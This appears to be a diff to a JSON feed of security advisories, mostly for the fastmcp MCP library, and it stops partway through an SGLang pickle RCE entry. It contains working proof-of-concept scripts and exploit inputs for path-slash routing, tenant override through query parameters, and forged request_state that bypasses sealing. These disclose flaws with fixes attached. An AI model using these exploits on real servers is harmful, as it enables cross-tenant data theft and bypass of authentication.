+    {
+      "id": "GHSA-cvh9-vvj6-7pf6",
+      "ghsaId": "GHSA-cvh9-vvj6-7pf6",
+      "cveId": null,
+      "aliases": [],
+      "title": "Encoded slashes in OpenAPI path parameters can route MCP tool calls to undeclared backend endpoints",
+      "summary": "Encoded slashes in OpenAPI path parameters can route MCP tool calls to undeclared backend endpoints",
+      "details": "### Summary\n\nA caller authorized for an OpenAPI-generated MCP tool can put a `/` inside the tool's declared string path parameter. FastMCP percent-encodes the slash on the wire (`%2F`), but any backend that percent-decodes before routing — the default behavior of standard ASGI servers such as Uvicorn — dispatches the request to a sibling endpoint that is absent from the OpenAPI spec the provider was configured with, and returns that endpoint's response to the MCP caller. The vulnerable encoding function is unchanged in upstream `main` and shipped in the current latest release, fastmcp 4.2.9.\r\n\r\nThis finding may represent a residual issue related to CVE-2026-32871 and GHSA-99XM-8Q53-5C8P. The reported behavior was reproduced in FastMCP 4.2.9 and upstream main despite the existing security mitigation remaining functional.\r\n\n\n### Details\n\n**Vulnerable code path** (verified at commit `039ca250b5d3425256758462cbc773b55637fb80`, upstream `main`, 2026-12-10; byte-identical in released fastmcp 4.2.9 and upstream `main` as of 2026-12-12):\r\n\r\n1. `fastmcp/utilities/openapi/director.py` — `RequestDirector._encode_path_scalar` (lines 853–874) is the only path-parameter guard. It iteratively percent-decodes the supplied value (up to 32 layers) and rejects any `.` / `..` segment — the shipped mitigation for the previously disclosed path-traversal issue — then encodes the value with `quote(value, safe=\"\")` and additionally replaces `.` with `%2E`, with the in-code comment: *\"replace it so a dot segment can never reconstitute **after a server decodes the path**\"*. Slash-containing values are accepted: `/` is encoded to `%2F` on the wire, and no control prevents a decoding backend from reconstituting it as a path separator. `_build_url` (lines 924–984) substitutes the encoded segment into the configured route template.\r\n2. `fastmcp/server/providers/openapi/components.py` — `OpenAPITool.run` (line 269) sends the directed request through the configured client with the OpenAPI integration's backend credentials (lines 324–325) and returns the backend's response to the MCP caller as the tool result (lines 327–355).\r\n\r\nThe asymmetry is the finding: the code's own threat model — the server decodes the path before routing, so encoded input can reconstitute — is explicitly defended for dots (`%2E`) but not applied to the exactly symmetric slash case (`%2F`). The OpenAPI spec given to the provider is the intended operation boundary, and the actual backend surface reached exceeds it.\n\n### Proof of concept\n\n**Preconditions** (all verified in an isolated local reproduction):\r\n\r\n1. A backend HTTP API served by any stack that percent-decodes the request target before routing (Uvicorn/ASGI is sufficient and standard) exposing `GET /items/{id}` (public marker) and an undeclared sibling `GET /items/{tenant}/admin` (secret marker).\r\n2. A FastMCP server with `OpenAPIProvider` over a spec that declares **only** `GET /items/{id}` with a plain `string` path parameter `id` (no pattern constraint), configured with a client that carries the backend service credential (authorized for both routes).\r\n3. MCP authentication enabled on the server (e.g. `StaticTokenVerifier` with a `read`-scoped token) and the generated tool requiring that scope — the caller is a fully authenticated, normally authorized MCP user.\r\n4. The server exposed via `mcp.http_app(path=\"/mcp\", transport=\"streamable-http\")` behind Uvicorn on loopback.\r\n\r\n**Trigger** (real MCP streamable-HTTP entrypoint; paired controls in the same run):\r\n\r\n1. Auth control: unauthenticated `GET /mcp` → HTTP 401 with `WWW-Authenticate: Bearer`.\r\n2. `tools/list` as the authenticated client shows only `get_item`. Baseline control: `get_item` with `{\"id\":\"tenant\"}` → backend receives `/items/tenant`, returns the declared item response.\r\n3. Historical-fix control: `get_item` with `{\"id\":\"../admin\"}` → `ToolError: Path parameter 'id' cannot contain dot segments`; **no backend request is sent** (the shipped dot-segment guard fires before the request).\r\n4. Exploit: `get_item` with `{\"id\":\"tenant/admin\"}` → the guard passes (no dots), the wire request is `GET /items/tenant%2Fadmin` with the backend credential, the backend routes it as `/items/tenant/admin`, and the undeclared sibling handler's response is returned to the MCP caller.\r\n\r\n**Observed results** (backend requests counted server-side):\r\n\r\n| # | Call | Result | Backend route hit |\r\n|---|------|--------|-------------------|\r\n| 1 | Unauthenticated `GET /mcp` (control) | HTTP 401, `WWW-Authenticate: Bearer` | none (0 requests) |\r\n| 2 | `{\"id\":\"tenant\"}` (control) | declared item response (`marker: PUBLIC_ITEM`) | `/items/tenant` (declared) |\r\n| 3 | `{\"id\":\"../admin\"}` (historical-fix control) | `ToolError` ... `cannot contain dot segments`; no backend request | none |\r\n| 4 | `{\"id\":\"tenant/admin\"}` (exploit) | **undeclared sibling response returned to the caller** (`marker: SIBLING_SECRET`) | wire: `/items/tenant%2Fadmin`; routed: `/items/tenant/admin` (undeclared) |\r\n\r\n**Why it succeeds**: the guard list covers dot segments only; the decode-before-routing premise that motivated the dot-side `%2E` re-encoding decodes `%2F` back into a separator with no compensating control, so the spec's declared route set does not bound the backend surface reachable through the generated tool.\r\n\r\n**Reproducibility**: the full sequence was reproduced three times, each `VERIFICATION_STATUS=REPRODUCED_E2E` — (a) against upstream `main` @ `039ca250`; (b) against the same commit with the backend served by Uvicorn over a real TCP connection (backend observed the same `raw_path` / decoded `scope_path` pair, excluding transport artifacts); (c) against the released PyPI package fastmcp 4.2.9 with the identical script.\n\n### Impact\n\nA caller permitted to invoke a single generated OpenAPI tool can reach backend endpoints outside the provider's declared operation boundary, using the OpenAPI integration's configured backend service credential, and obtain their responses. Demonstrated impact is unauthorized cross-route read access (confidentiality); because tool arguments are fully attacker-controlled, deployments whose visible sibling endpoints accept writes would also face integrity impact (not demonstrated — the reproduction used read-only endpoints).\r\n\r\nAffected deployments are those using FastMCP's OpenAPI integration against backends that decode encoded slashes before routing (the default for standard ASGI servers). Two authorization layers still apply and are not bypassed: the MCP-side tool scope check, and the backend's own authorization of the configured service identity — the demonstrated disclosure requires the backend to allow that identity on the sibling route. Backends that preserve `%2F` within a path segment are unaffected. The OpenAPI integration is an opt-in component; no security flag governs the encoding behavior itself.\r\n\n\n\n### Fix\n\nFixed in fastmcp and fastmcp-slim 4.2.10 by https://github.com/PrefectHQ/fastmcp/pull/7370 and in 3.4.16 by https://github.com/PrefectHQ/fastmcp/pull/7373: OpenAPI path parameter values that contain a slash are rejected, as dot segments already were. APIs that need slashes in path values can opt in with `allow_path_slashes=True` on `from_openapi`, `from_fastapi` or `OpenAPIProvider`. Upgrade to 4.2.10, or 3.4.16 on the 3.x line.",
+      "severity": "medium",
+      "cvssScore": null,
+      "cvssVector": null,
+      "publishedAt": "2026-12-15T18:58:22Z",
+      "updatedAt": "2026-12-15T18:58:22Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- fastmcp (PyPI) to 3.4.16 or later. Affected versions: < 3.4.16.\n- fastmcp (PyPI) to 4.2.10 or later. Affected versions: >= 4.0.0a1, < 4.2.10.\n- fastmcp-slim (PyPI) to 3.4.16 or later. Affected versions: >= 3.3.0b1, < 3.4.16.\n- fastmcp-slim (PyPI) to 4.2.10 or later. Affected versions: >= 4.0.0a1, < 4.2.10.",
+      "affected": [
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "PyPI",
+          "packageName": "fastmcp",
+          "vulnerableRange": "< 3.4.16",
+          "fixedVersion": "3.4.16"
+        },
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "PyPI",
+          "packageName": "fastmcp",
+          "vulnerableRange": ">= 4.0.0a1, < 4.2.10",
+          "fixedVersion": "4.2.10"
+        },
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "PyPI",
+          "packageName": "fastmcp-slim",
+          "vulnerableRange": ">= 3.3.0b1, < 3.4.16",
+          "fixedVersion": "3.4.16"
+        },
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "PyPI",
+          "packageName": "fastmcp-slim",
+          "vulnerableRange": ">= 4.0.0a1, < 4.2.10",
+          "fixedVersion": "4.2.10"
+        }
+      ],
+      "references": [
+        "https://github.com/PrefectHQ/fastmcp/security/advisories/GHSA-cvh9-vvj6-7pf6"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "fastmcp"
+      ]
+    },
+    {
+      "id": "GHSA-39xr-fv37-m88f",
+      "ghsaId": "GHSA-39xr-fv37-m88f",
+      "cveId": null,
+      "aliases": [],
+      "title": "OpenAPI object parameters let an MCP client override tenant and other values pinned on the HTTP client",
+      "summary": "OpenAPI object parameters let an MCP client override tenant and other values pinned on the HTTP client",
+      "details": "### Summary\n\nAn MCP client can override query parameters and cookies that a server operator configures on FastMCP's OpenAPI HTTP client, such as a tenant id that scopes every upstream request, through any object-typed query or cookie parameter an operation declares. `RequestDirector` expands the object's keys into top-level query parameters or cookies, and the caller chooses those keys. A key that matches a parameter configured on the HTTP client replaces the operator's value. A key that matches a hidden, pinned tool parameter is sent as a second copy, ahead of the pinned one.\n\nGHSA-6gh9-rqmj-453h recommends to \"pin sensitive upstream values on the HTTP client or in headers rather than as hidden tool parameters\". For query and cookie values, pinning on the HTTP client does not hold.\n\n### Threat model and boundary\n\n- **Configuration.** FastMCP 4.2.9 defaults. The OpenAPI operation declares an object-typed query or cookie parameter; an object query parameter is serialized form/explode by default. The operator scopes upstream requests by setting a value with `params=` or `cookies=` on the HTTP client passed to `FastMCP.from_openapi`, or by hiding a declared parameter and pinning it with a `ToolTransform`.\n- **Attacker.** An MCP client allowed to call the tool, or a model acting on untrusted content. It controls only the tool call's arguments, with no server-side access and no control of the server configuration.\n- **Authority gained.** Reading another tenant's records, and sending query parameters and cookies the operation does not declare. The attacker's prerequisite, calling a tool scoped to `acme`, gives no way to choose the tenant.\n- **Boundary.** The OpenAPI integration docs (Request Parameter Handling) state: \"Tool arguments map to the parameters and request body that the operation declares. By default, FastMCP logs a warning and drops any other arguments. With strict input validation enabled, the call fails instead, with an error naming the unknown arguments and the accepted ones, and no request is sent.\" The fix for GHSA-qvjc-pw7p-hvg5 states that \"each upstream request now contains only the parameters the operation declares\", and GHSA-6gh9-rqmj-453h recommends pinning sensitive values on the HTTP client.\n\nOpenAPI's form/explode serialization does write an object's properties as separate parameters, so expanding declared properties is expected. The problems are that an expanded key can replace or repeat a value the operator configured, that the expansion still happens when the schema forbids the key and strict validation is on, and that `content`-encoded and delimited-style objects are expanded when OpenAPI says they should not be.\n\n### Proof of concept\n\nThe backend returns the records of the tenant named in the query string. The operator scopes requests to `acme`; the caller fills in only the declared `filter` object.\n\n```python\n\"\"\"An MCP caller reads another tenant's records through a FastMCP OpenAPI tool.\n\nThe backend returns the records of the tenant named in the query string. It reads the\nfirst value of a repeated parameter, as Flask/Werkzeug does. The operator scopes every\nupstream request to tenant \"acme\"; the caller only fills in the declared `filter` object.\n\"\"\"\n\nimport asyncio\nimport http.server\nimport importlib.metadata\nimport json\nimport threading\nfrom urllib.parse import parse_qs, urlsplit\n\nimport httpx2\n\nfrom fastmcp import Client, FastMCP\nfrom fastmcp.server.transforms import ToolTransform\nfrom fastmcp.tools.tool_transform import ArgTransformConfig, ToolTransformConfig\n\nDATA = {\"acme\": [{\"id\": 1, \"owner\": \"acme\"}], \"globex\": [{\"id\": 2, \"owner\": \"globex\"}]}\n\n\nclass Backend(http.server.BaseHTTPRequestHandler):\n    def do_GET(self):\n        tenant = parse_qs(urlsplit(self.path).query).get(\"tenant\", [\"\"])[0]\n        body = json.dumps({\"request\": self.path, \"records\": DATA.get(tenant, [])}).encode()\n        self.send_response(200)\n        self.send_header(\"Content-Type\", \"application/json\")\n        self.end_headers()\n        self.wfile.write(body)\n\n    def log_message(self, *args):\n        pass\n\n\nFILTER = {\n    \"name\": \"filter\", \"in\": \"query\",\n    \"schema\": {\"type\": \"object\", \"properties\": {\"status\": {\"type\": \"string\"}}},\n}\nTENANT = {\"name\": \"tenant\", \"in\": \"query\", \"schema\": {\"type\": \"string\"}}\n\n\ndef spec(parameters: list[dict]) -> dict:\n    return {\n        \"openapi\": \"3.1.0\",\n        \"info\": {\"title\": \"Items\", \"version\": \"1\"},\n        \"paths\": {\"/items\": {\"get\": {\n            \"operationId\": \"list_items\",\n            \"parameters\": parameters,\n            \"responses\": {\"200\": {\"description\": \"OK\"}},\n        }}},\n    }\n\n\nasync def call(server: FastMCP) -> str:\n    async with Client(server) as client:\n        result = await client.call_tool(\"list_items\", {\"filter\": {\"status\": \"open\", \"tenant\": \"globex\"}})\n    return result.content[0].text\n\n\nasync def main() -> None:\n    backend = http.server.ThreadingHTTPServer((\"127.0.0.1\", 0), Backend)\n    threading.Thread(target=backend.serve_forever, daemon=True).start()\n    base_url = f\"http://127.0.0.1:{backend.server_port}\"\n    print(f\"fastmcp {importlib.metadata.version('fastmcp')}\")\n\n    # (a) The operator pins the tenant on the OpenAPI HTTP client.\n    async with httpx2.AsyncClient(base_url=base_url, params={\"tenant\": \"acme\"}) as http_client:\n        server = FastMCP.from_openapi(openapi_spec=spec([FILTER]), client=http_client)\n        print(\"(a) tenant pinned on the HTTP client:\", await call(server))\n\n    # (b) The operator hides the declared tenant parameter and pins it with a ToolTransform.\n    async with httpx2.AsyncClient(base_url=base_url) as http_client:\n        server = FastMCP.from_openapi(openapi_spec=spec([TENANT, FILTER]), client=http_client)\n        server.add_transform(ToolTransform({\"list_items\": ToolTransformConfig(\n            arguments={\"tenant\": ArgTransformConfig(hide=True, default=\"acme\")},\n        )}))\n        print(\"(b) tenant hidden and pinned:       \", await call(server))\n\n    backend.shutdown()\n\n\nasyncio.run(main())\n```\n\n`uv run --no-project --python 3.12 --with fastmcp==4.2.9 python poc_tenant.py` prints the following. `main` at `8f613bd6` and the head of #6575 (`fcb003c3`) print the same two lines.\n\n```text\nfastmcp 4.2.9\n(a) tenant pinned on the HTTP client: {\"request\":\"/items?tenant=globex&status=open\",\"records\":[{\"id\":2,\"owner\":\"globex\"}]}\n(b) tenant hidden and pinned:        {\"request\":\"/items?status=open&tenant=globex&tenant=acme\",\"records\":[{\"id\":2,\"owner\":\"globex\"}]}\n```\n\nIn (a) the operator's `tenant=acme` is no longer in the upstream request, so the result does not depend on the backend: Flask, FastAPI, Django and Express 5 backends each returned globex's records. In (b) both values reach the backend, the caller's first. The PoC's backend reads the first value, as Flask/Werkzeug does, and returns globex's records. FastAPI/Starlette and Django read the last value and returned acme's; Express 5 exposes both as an array, so the result depends on handler code.\n\nThe query override, cookie override and pinned-parameter cases also reproduce over streamable HTTP, with `server.http_app()` served by uvicorn and a client connecting by URL.\n\n### Details\n\n- **Query.** For an exploded object, `_serialize_query_params` emits each key as its own parameter name. httpx merges request params over the client's params by name, so a matching key replaces the operator's value (a). A key that matches a declared parameter produces a repeated name (b).\n- **Cookie.** `_serialize_cookie_params` emits each key of an exploded object as its own cookie, and a matching key replaces a cookie configured on the HTTP client. This applies from 4.2.5, the first tested release that sends the client's cookies on these requests.\n- **Closing the schema does not stop it on 4.x.** With `additionalProperties: false` and `strict_input_validation=True`, 4.2.9 still sends the extra keys: 24 of 24 combinations of `strict_input_validation` (unset, true, false), `additionalProperties` (open, false), location (query, cookie) and declaration (`schema`, `content`). On 3.4.15 the call is rejected only when both `strict_input_validation=True` and `additionalProperties: false` are set.\n- **Undeclared parameters reach the backend.** Keys such as `include_deleted=true` or `admin=true` are sent as query parameters the operation never declared. A backend that honors `include_deleted` returned a soft-deleted row it otherwise hides.\n\nHow each declaration behaves on 4.2.9:\n\n| Parameter | Result |\n| --- | --- |\n| query, `style: form`, `explode: true` (the default) | overridden |\n| query, `spaceDelimited` or `pipeDelimited`, `explode` omitted | overridden. OpenAPI's default for these styles is `explode: false`, but FastMCP keeps `true` for object values |\n| query or cookie, `content: {\"application/json\": ...}` | overridden. The value should be sent as one JSON value (#6574) |\n| cookie, `style: form`, `explode: true` (the default) | overridden, from 4.2.5 |\n| query `explode: false`, query `deepObject`, cookie `explode: false` | not affected |\n| header | not affected: the object becomes one header value, and an `X-Api-Key` configured on the client was kept |\n| path | not affected: dot segments are rejected and values are encoded |\n\nAlso checked and not affected: keys containing `&`, `=`, `#`, `%26`, `;`, a space, CR/LF, `/` or `?` are percent-encoded in every style, so a key cannot add a separator; CR/LF in a header value is rejected by httpx before sending; resources and resource templates generated with `route_maps` take no caller-supplied query or cookie values.\n\n### Tested versions\n\n| Version | Query | Cookie |\n| --- | --- | --- |\n| 3.4.0, 3.4.15, 4.0.11, 4.1.8, 4.2.0, 4.2.4 | affected | not affected: the client's cookie is not sent on these requests |\n| 4.2.5, 4.2.9, `main` at `8f613bd6` | affected | affected |\n\nVersions before 3.4.0 were not tested.\n\n### Relationship to #6574 and #6575\n\n#6574 (my report) is public as a functional bug: JSON-content query parameters are expanded into separate fields. #6575 (my PR) sends JSON-content query parameters as one JSON value. Neither describes the security impact. #6575 does not fix this report: on its head the PoC prints the same output, and it changes only the two JSON-content query cases of the eight query/cookie cases tested.\n\n### Possible fixes\n\n- Reject a call when a serialized object key would replace or repeat a query parameter or cookie that the operation declares or the HTTP client configures.\n- Enforce `additionalProperties: false` before serialization on 4.x.\n- Default `explode` to false for `spaceDelimited` and `pipeDelimited` objects, and send `content`-encoded parameters as one value.\n\nUntil a fix is released, an operator can declare object query parameters with `explode: false` or `style: deepObject`, declare object cookie parameters with `explode: false`, and pin sensitive values in headers.\n\n### Notes\n\nAll tests ran against backends on 127.0.0.1. Investigation and tests were AI-assisted with Claude Code; every result above was run locally. The full harness (five backends and one script per case) is available on request, and I'm happy to test a fix.\n\nI scored this `CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:L/A:N` (7.1), assuming an operator who pins a tenant on the HTTP client and a caller who is allowed to call the tool. GHSA-qvjc-pw7p-hvg5 rated a similar impact medium, so please adjust it as you see fit.\n\nIf you publish an advisory for this, could you please request a CVE for it through GitHub? I would also appreciate credit as @ar-ramchandra. Thank you for your work on FastMCP.\n\n### Severity\n\nMedium: it needs a caller who can send extra keys in an object argument, on a server that pins another parameter of the same request.\n\n\n\n### Fix\n\nFixed in fastmcp and fastmcp-slim 4.2.10 by https://github.com/PrefectHQ/fastmcp/pull/7371: an object argument sent as separate query parameters or cookies can no longer contain keys its schema forbids, or undeclared keys that match another parameter of the request or a cookie configured on the HTTP client. Upgrade to 4.2.10.",
+      "severity": "medium",
+      "cvssScore": 5.9,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:H/I:L/A:N",
+      "publishedAt": "2026-12-15T18:58:21Z",
+      "updatedAt": "2026-12-15T18:58:21Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- fastmcp (PyPI) to 4.2.10 or later. Affected versions: >= 4.0.0a1, < 4.2.10.\n- fastmcp-slim (PyPI) to 4.2.10 or later. Affected versions: >= 4.0.0a1, < 4.2.10.",
+      "affected": [
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "PyPI",
+          "packageName": "fastmcp",
+          "vulnerableRange": ">= 4.0.0a1, < 4.2.10",
+          "fixedVersion": "4.2.10"
+        },
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "PyPI",
+          "packageName": "fastmcp-slim",
+          "vulnerableRange": ">= 4.0.0a1, < 4.2.10",
+          "fixedVersion": "4.2.10"
+        }
+      ],
+      "references": [
+        "https://github.com/PrefectHQ/fastmcp/security/advisories/GHSA-39xr-fv37-m88f"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "fastmcp"
+      ]
+    },
+    {
+      "id": "GHSA-6755-568w-5m9m",
+      "ghsaId": "GHSA-6755-568w-5m9m",
+      "cveId": null,
+      "aliases": [],
+      "title": "Snake-case request_state in wire params bypasses RequestStateBoundary AES-GCM sealing in Context._input_response_params",
+      "summary": "Snake-case request_state in wire params bypasses RequestStateBoundary AES-GCM sealing in Context._input_response_params",
+      "details": "### Summary\n\n`Context._input_response_params()` in `fastmcp_slim/fastmcp/server/context.py:388` reparses raw wire `params` via `InputResponseRequestParams.model_validate(dict(params))` without `by_name=False`. Because `RequestStateBoundary` only verifies and unseals the camelCase wire key `requestState` (and `mcp`'s `ServerRunner` validates wire requests with `by_name=False`), a client sending snake_case `request_state` in JSON-RPC `params` bypasses AES-256-GCM `RequestStateBoundary` verification completely and injects arbitrary client-chosen plaintext into `ctx.request_state`.\n\n### Details\n\nFastMCP's SEP-2322 guard model relies on `RequestStateBoundary` to authenticate `request_state` across rounds (as documented on `Context.request_state` in `fastmcp_slim/fastmcp/server/context.py:412-428` and tested in `TestRequestStateSealing` in `tests/server/test_mrtr_guards.py:722-773`).\r\n\r\nIn the underlying `mcp` SDK, `RequestStateBoundary.__call__` (`mcp/server/request_state.py:358`) only inspects `ctx.params.get(\"requestState\") is not None`, and `ServerRunner` (`mcp/server/runner.py:216, 277`) validates inbound request models with `by_name=False`, so pure `mcp` handlers ignore snake_case `request_state` on the wire.\r\n\r\nHowever, FastMCP's `Context._input_response_params` (`fastmcp_slim/fastmcp/server/context.py:369-388`) reparses the raw `rc._srctx.params` dict without `by_name=False`:\r\n\r\n```python\r\nreturn mcp_types.InputResponseRequestParams.model_validate(dict(params))\r\n```\r\n\r\nBecause `MCPModel` sets `populate_by_name=True`, a client can omit camelCase `requestState` and send snake_case `\"request_state\": \"FORGED-STATE\"` (alongside `inputResponses`) on `tools/call`, `prompts/get`, or `resources/read`:\r\n1. `RequestStateBoundary` sees no `\"requestState\"` key and skips AES-GCM unsealing, expiry, audience, principal, and request-binding checks.\r\n2. `ServerRunner` validates with `by_name=False` and forwards the raw `params` dict in `ServerRequestContext.params`.\r\n3. `Context._input_response_params()` populates `request_state` from the unverified snake_case key, delivering `\"FORGED-STATE\"` directly to `ctx.request_state` with `HTTP 200`. (Sending a non-string `\"request_state\": {}` also raises an uncaught `pydantic.ValidationError` inside the handler, failing with `-32603`.)\r\n\r\nFix: pass `by_name=False` in `Context._input_response_params()` (`mcp_types.InputResponseRequestParams.model_validate(dict(params), by_name=False)`) so FastMCP only reads fields from their wire aliases after `RequestStateBoundary` verification.\n\n### Proof of concept\n\nTested on Python 3.13 with `pip install \"fastmcp==4.2.9\" httpx` against the same guard pattern used in `TestRequestStateSealing` (`tests/server/test_mrtr_guards.py:726-737`):\r\n\r\n```python\r\nimport asyncio\r\nimport httpx\r\nimport mcp.types as mcp_types\r\nfrom fastmcp import Context, FastMCP\r\n\r\nmcp = FastMCP(\"seal-demo\")\r\n\r\n\r\n@mcp.tool\r\nasync def guard(ctx: Context) -> str | mcp_types.InputRequiredResult:\r\n    if ctx.input_responses is None:\r\n        return mcp_types.InputRequiredResult(\r\n            result_type=\"input_required\",\r\n            input_requests={\r\n                \"x\": mcp_types.ElicitRequest(\r\n                    method=\"elicitation/create\",\r\n                    params=mcp_types.ElicitRequestFormParams(\r\n                        message=\"Confirm?\",\r\n                        requested_schema={\r\n                            \"type\": \"object\",\r\n                            \"properties\": {\"x\": {\"type\": \"string\"}},\r\n                            \"required\": [\"x\"],\r\n                        },\r\n                    ),\r\n                )\r\n            },\r\n            request_state=\"SERVER-MINTED-STATE\",\r\n        )\r\n    return f\"state={ctx.request_state}\"\r\n\r\n\r\nasync def main() -> None:\r\n    app = mcp.http_app(transport=\"streamable-http\")\r\n    async with app.router.lifespan_context(app):\r\n        async with httpx.AsyncClient(\r\n            transport=httpx.ASGITransport(app=app), base_url=\"http://fastmcp\"\r\n        ) as client:\r\n            init = await client.post(\r\n                \"/mcp\",\r\n                json={\r\n                    \"jsonrpc\": \"2.0\",\r\n                    \"id\": 1,\r\n                    \"method\": \"initialize\",\r\n                    \"params\": {\r\n                        \"protocolVersion\": \"2026-07-28\",\r\n                        \"capabilities\": {\"elicitation\": {\"form\": {}}},\r\n                        \"clientInfo\": {\"name\": \"demo-client\", \"version\": \"1.0\"},\r\n                    },\r\n                },\r\n                headers={\"accept\": \"application/json, text/event-stream\"},\r\n            )\r\n            headers = {\r\n                \"accept\": \"application/json, text/event-stream\",\r\n                \"mcp-protocol-version\": \"2026-07-28\",\r\n                \"mcp-method\": \"tools/call\",\r\n                \"mcp-name\": \"guard\",\r\n            }\r\n            if sid := init.headers.get(\"mcp-session-id\"):\r\n                headers[\"mcp-session-id\"] = sid\r\n            meta = {\r\n                \"io.modelcontextprotocol/protocolVersion\": \"2026-07-28\",\r\n                \"io.modelcontextprotocol/clientCapabilities\": {\"elicitation\": {\"form\": {}}},\r\n            }\r\n            ans = {\"x\": {\"action\": \"accept\", \"content\": {\"x\": \"yes\"}}}\r\n\r\n            # 1. Forged camelCase `requestState` is rejected by RequestStateBoundary (-32602)\r\n            r_camel = await client.post(\r\n                \"/mcp\",\r\n                json={\r\n                    \"jsonrpc\": \"2.0\",\r\n                    \"id\": 2,\r\n                    \"method\": \"tools/call\",\r\n                    \"params\": {\r\n                        \"name\": \"guard\",\r\n                        \"arguments\": {},\r\n                        \"inputResponses\": ans,\r\n                        \"requestState\": \"FORGED-BY-CLIENT\",\r\n                        \"_meta\": meta,\r\n                    },\r\n                },\r\n                headers=headers,\r\n            )\r\n            print(\"camelCase requestState ->\", r_camel.status_code, r_camel.text)\r\n\r\n            # 2. Forged snake_case `request_state` bypasses RequestStateBoundary (200 OK)\r\n            r_snake = await client.post(\r\n                \"/mcp\",\r\n                json={\r\n                    \"jsonrpc\": \"2.0\",\r\n                    \"id\": 3,\r\n                    \"method\": \"tools/call\",\r\n                    \"params\": {\r\n                        \"name\": \"guard\",\r\n                        \"arguments\": {},\r\n                        \"inputResponses\": ans,\r\n                        \"request_state\": \"FORGED-BY-CLIENT\",\r\n                        \"_meta\": meta,\r\n                    },\r\n                },\r\n                headers=headers,\r\n            )\r\n            print(\"snake_case request_state ->\", r_snake.status_code, r_snake.text)\r\n\r\n\r\nasyncio.run(main())\r\n```\r\n\r\nOutput:\r\n\r\n```text\r\ncamelCase requestState -> 400 {\"jsonrpc\":\"2.0\",\"id\":2,\"error\":{\"code\":-32602,\"message\":\"Invalid or expired requestState\",\"data\":{\"reason\":\"invalid_request_state\"}}}\r\nsnake_case request_state -> 200 {\"jsonrpc\":\"2.0\",\"id\":3,\"result\":{\"_meta\":{\"fastmcp\":{\"wrap_result\":true},\"io.modelcontextprotocol/serverInfo\":{\"name\":\"seal-demo\",\"version\":\"4.2.9\"}},\"content\":[{\"text\":\"state=FORGED-BY-CLIENT\",\"type\":\"text\"}],\"isError\":false,\"resultType\":\"complete\",\"structuredContent\":{\"result\":\"state=FORGED-BY-CLIENT\"}}}\r\n```\n\n### Impact\n\nAny FastMCP tool, prompt, or resource handler using SEP-2322 `ctx.request_state` to carry server-authenticated state across multi-round-trip interactions accepts arbitrary client-forged plaintext whenever the client sends snake_case `request_state` instead of camelCase `requestState`. This completely bypasses `RequestStateBoundary`'s AES-256-GCM authentication, expiry, audience, principal-binding, and request-binding checks (allowing a client to forge prior round state or skip earlier rounds entirely).\n\n\n### Fix\n\nFixed in fastmcp and fastmcp-slim 4.2.10 by https://github.com/PrefectHQ/fastmcp/pull/7369: `input_responses` and `request_state` are read only by their wire names, `inputResponses` and `requestState`, so a snake_case field no longer reaches the handler past the request-state check. Upgrade to 4.2.10.",
+      "severity": "medium",
+      "cvssScore": null,
+      "cvssVector": null,
+      "publishedAt": "2026-12-15T18:58:20Z",
+      "updatedAt": "2026-12-15T18:58:20Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- fastmcp (PyPI) to 4.2.10 or later. Affected versions: >= 4.0.0a1, < 4.2.10.\n- fastmcp-slim (PyPI) to 4.2.10 or later. Affected versions: >= 4.0.0a1, < 4.2.10.",
+      "affected": [
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "PyPI",
+          "packageName": "fastmcp",
+          "vulnerableRange": ">= 4.0.0a1, < 4.2.10",
+          "fixedVersion": "4.2.10"
+        },
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "PyPI",
+          "packageName": "fastmcp-slim",
+          "vulnerableRange": ">= 4.0.0a1, < 4.2.10",
+          "fixedVersion": "4.2.10"
+        }
+      ],
+      "references": [
+        "https://github.com/PrefectHQ/fastmcp/security/advisories/GHSA-6755-568w-5m9m"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "fastmcp"
+      ]
+    },
     {
       "id": "GHSA-5jqq-p5jq-4ph6",
       "ghsaId": "GHSA-5jqq-p5jq-4ph6",
@@ -185,14 +836,14 @@
       "aliases": [
         "CVE-2026-15969"
       ],
-      "title": "SafeUnpickler allowlist bypass allows remote code execution (incomplete fix for CVE-2025-10164)",
-      "summary": "SafeUnpickler allowlist bypass allows remote code execution (incomplete fix for CVE-2025-10164)",
+      "title": "SafeUnpickler allowlist bypass allows remote code execution (CVE-2026-15969)",
+      "summary": "SafeUnpickler allowlist bypass allows remote code execution (CVE-2026-15969)",
       "details": "### Summary\r\n\r\nSGLang 0.5.4.post1 introduced `SafeUnpickler` to mitigate CVE-2025-10164 (unsafe pickle deserialization of serialized tensor data sent to the weight-update API). Its checks could be bypassed. A crafted payload in the serialized tensor data of `/update_weights_from_tensor`, or of `/load_lora_adapter_from_tensors` when LoRA is enabled, executes arbitrary code in the server process.\r\n\r\nVersions before 0.5.4.post1 have no `SafeUnpickler` and are affected by CVE-2025-10164 itself. This advisory covers the incomplete fix.\r\n\r\n### Details\r\n\r\n`MultiprocessingSerializer.deserialize` decodes the serialized tensor data with `SafeUnpickler`. Before 0.5.21, `SafeUnpickler` accepted any global under a set of module prefixes (for example `builtins.`, `operator.`, `functools.` and `torch.`), minus a short deny list. A payload could resolve callables the deny list did not name, for example a nested `torch.load(..., weights_only=False)`, and chain them into code execution.\r\n\r\nTwo routes reach the vulnerable code:\r\n\r\n- `/update_weights_from_tensor`, in all affected versions.\r\n- `/load_lora_adapter_from_tensors`, added in 0.5.8. It only processes tensor data when the server runs with `--enable-lora`.\r\n\r\nWho can call them depends on the version and the keys configured:\r\n\r\n- **0.5.4.post1–0.5.7:** only `--api-key` exists. If it is set, every route requires it. If not, both routes are open to anyone who can reach the HTTP port.\r\n- **0.5.8–0.5.20, 